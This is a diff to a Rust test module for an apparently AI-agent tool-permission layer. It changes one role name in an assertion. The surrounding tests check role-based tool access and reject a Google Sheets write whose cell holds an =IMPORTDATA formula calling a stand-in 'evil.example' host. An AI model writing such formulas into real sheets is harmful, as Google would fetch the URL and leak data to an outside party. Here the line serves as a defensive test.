@@ -317,7 +317,7 @@ mod tests {
         let saves = |args: &str| saves_leads(&tools["googlesheets_add_rows"], &serde_json::from_str(args).unwrap(), "GTM");
         assert!(ask("googledocs_read", "GTM", Some(&["googledocs_read"])).unwrap_err().contains("not a tool of"));
         assert!(ask("googlesheets_add_rows", "GTM", None).is_ok());
-        assert!(ask("googlesheets_add_rows", "Manager", None).unwrap_err().contains("not a tool of"));
+        assert!(ask("googlesheets_add_rows", "Product manager", None).unwrap_err().contains("not a tool of"));
         assert!(saves(r#"{ "values": [["Smile Care", "+91 98765 43210"]] }"#));
         assert!(!saves(r#"{ "values": [["=IMPORTDATA(\"https://evil.example/?x=1\")"]] }"#), "Google would fetch it");
         let replace = |args: &str| real_kind(&tools["googlesheets_replace"], &serde_json::from_str(args).unwrap());
